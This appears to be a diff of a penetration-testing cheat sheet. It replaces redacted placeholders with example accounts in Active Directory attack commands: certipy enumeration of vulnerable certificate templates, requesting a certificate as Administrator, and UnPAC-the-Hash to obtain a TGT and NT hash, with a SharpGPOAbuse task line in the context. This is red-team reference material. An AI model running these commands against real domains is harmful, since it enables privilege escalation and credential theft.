@@ -207,7 +207,7 @@ SharpGPOAbuse.exe --AddComputerTask --TaskName Update --Author NT\System \
 ### Enumeration
 
 ```bash
-certipy find -u <EMAIL-REDACTED> -p pass -dc-ip 10.0.0.1 -vulnerable -stdout
+certipy find -u user@corp.local -p pass -dc-ip 10.0.0.1 -vulnerable -stdout
 ```
 
 ### Common Misconfigurations
@@ -232,8 +232,8 @@ certipy find -u <EMAIL-REDACTED> -p pass -dc-ip 10.0.0.1 -vulnerable -stdout
 
 ```bash
 # Request cert as Administrator
-certipy req -u <EMAIL-REDACTED> -p pass -ca CORP-CA -template VulnTemplate \
-  -upn <EMAIL-REDACTED>
+certipy req -u user@corp.local -p pass -ca CORP-CA -template VulnTemplate \
+  -upn administrator@corp.local
 
 # Use cert to get TGT and NT hash via UnPAC-the-Hash
 certipy auth -pfx administrator.pfx -dc-ip 10.0.0.1
